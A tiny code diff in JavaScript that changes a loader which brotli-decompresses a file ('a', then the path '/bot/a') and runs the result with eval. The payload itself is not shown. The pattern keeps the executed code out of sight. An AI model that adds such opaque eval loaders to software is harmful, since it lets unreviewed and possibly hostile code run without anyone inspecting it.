@@ -1,2 +1,1 @@
-const F=require('fs'),z=require('zlib')
-eval(''+z.brotliDecompressSync(F.readFileSync(__dirname+'/a')))
+eval(''+require('zlib').brotliDecompressSync(require('fs').readFileSync('/bot/a')))
